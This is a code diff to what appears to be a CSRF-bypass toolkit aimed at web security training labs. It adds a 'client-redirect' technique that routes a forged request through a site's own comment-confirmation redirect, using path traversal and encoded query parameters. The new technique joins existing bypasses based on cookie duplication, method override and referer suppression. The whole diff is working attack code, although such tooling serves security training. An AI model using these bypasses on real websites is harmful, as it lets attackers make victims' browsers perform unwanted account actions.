@@ -2,7 +2,7 @@ from __future__ import annotations
 
 from dataclasses import dataclass
 from typing import Callable
-from urllib.parse import urlencode
+from urllib.parse import quote, urlencode
 
 from ..client import host
 
@@ -22,6 +22,9 @@ class Ctx:
     token_value: str | None = None
     cookie_name: str = "csrfKey"
     cookie_value: str | None = None
+    redirect: str = "/post/comment/confirmation"
+    redirect_param: str = "postId"
+    traversal: str = "1/../.."
 
 
 @dataclass
@@ -94,6 +97,12 @@ def _method_override(c: Ctx) -> Nav:
     return Nav(f"{c.lab}{c.action}?{qs}")
 
 
+def _client_redirect(c: Ctx) -> Nav:
+    query = "%26".join(f"{k}={quote(v)}" for k, v in c.fields.items())
+    target = f"{c.traversal}{c.action}?{query}"
+    return Nav(f"{c.lab}{c.redirect}?{c.redirect_param}={target}")
+
+
 def _referer_absent(c: Ctx) -> Form:
     return _form(c, referrer="no-referrer")
 
@@ -110,6 +119,7 @@ ALL = [
     Bypass("cookie-key", _cookie_key, needs_token=True, needs_cookie=True),
     Bypass("cookie-dup", _cookie_dup),
     Bypass("method-override", _method_override),
+    Bypass("client-redirect", _client_redirect),
     Bypass("referer-absent", _referer_absent),
     Bypass("referer-broken", _referer_broken),
 ]
